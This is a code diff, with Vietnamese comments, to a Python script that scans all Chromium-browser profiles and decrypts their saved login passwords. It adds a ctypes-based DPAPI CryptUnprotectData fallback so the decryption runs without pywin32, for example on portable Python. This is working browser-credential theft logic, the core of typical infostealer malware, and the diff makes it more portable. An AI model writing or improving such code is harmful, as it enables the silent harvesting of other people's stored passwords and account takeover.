@@ -60,6 +60,8 @@ try:
     import win32crypt
 except ImportError:
     win32crypt = None
+import ctypes
+from ctypes import wintypes
 import hashlib
 import hmac
 import binascii
@@ -214,6 +216,43 @@ BROWSERS = {
 # Thứ tự quét đủ profile (Default, Profile *, …) — giống test/check_login_data + check_extensions
 SCAN_BROWSERS = ('Chrome', 'Brave', 'Edge', 'Opera', 'Opera GX', 'Vivaldi')
 
+
+def _dpapi_unprotect(blob: bytes) -> bytes:
+    """Windows DPAPI via crypt32 (no pywin32 required — PBS portable Python)."""
+    if sys.platform != "win32":
+        raise RuntimeError("DPAPI is Windows-only")
+
+    class _DATA_BLOB(ctypes.Structure):
+        _fields_ = [("cbData", wintypes.DWORD), ("pbData", ctypes.POINTER(ctypes.c_byte))]
+
+    def _to_blob(buf: bytes) -> _DATA_BLOB:
+        raw = (ctypes.c_byte * len(buf))(*buf)
+        return _DATA_BLOB(len(buf), raw)
+
+    in_blob = _to_blob(blob)
+    out_blob = _DATA_BLOB()
+    if not ctypes.windll.crypt32.CryptUnprotectData(
+        ctypes.byref(in_blob),
+        None,
+        None,
+        None,
+        None,
+        0,
+        ctypes.byref(out_blob),
+    ):
+        raise OSError("CryptUnprotectData failed")
+    try:
+        return ctypes.string_at(out_blob.pbData, out_blob.cbData)
+    finally:
+        ctypes.windll.kernel32.LocalFree(out_blob.pbData)
+
+
+def _crypt_unprotect_data(blob: bytes) -> bytes:
+    if win32crypt is not None:
+        return win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1]
+    return _dpapi_unprotect(blob)
+
+
 def _get_master_key_windows(rel_path):
     """Windows: Local State -> encrypted_key -> bỏ 'DPAPI' 5 byte -> CryptUnprotectData -> 32B."""
     local_state_path = os.path.join(os.environ.get('LOCALAPPDATA', ''), rel_path, 'User Data', 'Local State')
@@ -221,7 +260,7 @@ def _get_master_key_windows(rel_path):
         local_state = json.load(f)
     encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])
     assert encrypted_key[:5] == b'DPAPI', 'DPAPI prefix (5 byte) sai'
-    return win32crypt.CryptUnprotectData(encrypted_key[5:], None, None, None, 0)[1]  # 32B
+    return _crypt_unprotect_data(encrypted_key[5:])  # 32B
 
 def _get_master_key_macos(service):
     """macOS: Keychain '<App> Safe Storage' -> PBKDF2-HMAC-SHA1(base64-string, saltysalt, 1003) -> 16B."""
@@ -325,9 +364,9 @@ def decrypt_chrome_login_password(password_value, master_key):
         plain = decrypt_password_value(blob, master_key)
         return plain.decode('utf-8')
     except Exception:
-        if sys.platform == 'win32' and win32crypt and blob[:3] not in (b'v10', b'v11', b'v20'):
+        if sys.platform == 'win32' and blob[:3] not in (b'v10', b'v11', b'v20'):
             try:
-                return win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1].decode('utf-8')
+                return _crypt_unprotect_data(blob).decode('utf-8')
             except Exception:
                 pass
         return None
